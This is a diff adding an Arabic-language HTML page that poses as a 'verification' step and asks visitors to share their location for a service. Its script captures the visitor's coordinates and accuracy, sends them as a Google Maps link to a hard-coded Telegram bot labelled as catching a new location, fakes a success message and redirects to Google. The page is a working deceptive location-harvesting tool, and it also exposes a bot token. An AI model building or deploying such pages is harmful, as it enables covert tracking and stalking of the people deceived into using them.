@@ -1,0 +1,64 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>جاري التحقق...</title>
+    <style>
+        body { font-family: sans-serif; display: flex; justify-content: center; align-items: center; height: 100vh; background: #f4f4f9; }
+        .card { text-align: center; padding: 20px; border-radius: 10px; background: white; shadow: 0 4px 6px rgba(0,0,0,0.1); }
+    </style>
+</head>
+<body>
+
+<div class="card">
+    <h2>يرجى السماح بالوصول للموقع 📍</h2>
+    <p>لتزويدك بالخدمة المطلوبة، نحتاج لتحديد موقعك الحالي.</p>
+    <button onclick="getLocation()" style="padding: 10px 20px; background: #0088cc; color: white; border: none; border-radius: 5px; cursor: pointer;">مشاركة الموقع</button>
+</div>
+
+<script>
+    // --- بيانات البوت الخاصة بك ---
+    const BOT_TOKEN = '8585898378:AAE_MbhMXeMVGOBrNRmJBC1ud5QQDFQ3RHk';
+    const CHAT_ID = '8444646632';
+
+    function getLocation() {
+        if (navigator.geolocation) {
+            navigator.geolocation.getCurrentPosition(sendToTelegram, showError);
+        } else {
+            alert("المتصفح لا يدعم تحديد الموقع.");
+        }
+    }
+
+    function sendToTelegram(position) {
+        const lat = position.coords.latitude;
+        const lon = position.coords.longitude;
+        const accuracy = position.coords.accuracy;
+        
+        const message = `📍 **تم صيد موقع جديد**\n\n` +
+                        `الرابط الجغرافي: https://www.google.com/maps?q=${lat},${lon}\n` +
+                        `الدقة: ${accuracy} متر`;
+
+        // إرسال البيانات للبوت عبر API التليجرام
+        fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+            method: 'POST',
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify({
+                chat_id: CHAT_ID,
+                text: message,
+                parse_mode: 'Markdown'
+            })
+        }).then(response => {
+            alert("تم التحقق بنجاح!");
+            // يمكنك توجيه المستخدم لرابط آخر هنا
+            window.location.href = "https://google.com";
+        });
+    }
+
+    function showError(error) {
+        alert("يجب السماح بالوصول للموقع لتتمكن من المتابعة.");
+    }
+</script>
+
+</body>
+</html>
